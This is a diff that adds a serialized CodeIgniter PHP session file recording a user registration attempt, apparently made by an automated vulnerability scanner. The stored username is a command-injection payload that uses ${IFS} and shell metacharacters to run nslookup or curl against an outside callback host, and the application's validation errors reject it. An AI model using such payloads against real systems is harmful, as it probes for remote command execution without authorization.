@@ -1,0 +1,3 @@
+__ci_last_regenerate|i:1714280950;form_data|a:7:{s:16:"confirm_password";s:16:"u]H[ww6KrA9F.x-F";s:5:"email";s:19:"testing@example.com";s:9:"firstname";s:8:"QPbmCRVM";s:8:"lastname";s:8:"QPbmCRVM";s:8:"password";s:16:"u]H[ww6KrA9F.x-F";s:6:"submit";s:8:"Register";s:8:"username";s:209:"&(nslookup${IFS}-q${IFS}cname${IFS}hitdgvmixcpfi316ff.bxss.me||curl${IFS}hitdgvmixcpfi316ff.bxss.me)&'\"`0&(nslookup${IFS}-q${IFS}cname${IFS}hitdgvmixcpfi316ff.bxss.me||curl${IFS}hitdgvmixcpfi316ff.bxss.me)&`'";}__ci_vars|a:2:{s:9:"form_data";s:3:"new";s:6:"errors";s:3:"new";}errors|s:121:"<p>The Username field may only contain alpha-numeric characters.</p>
+<p>The Email field must contain a unique value.</p>
+";
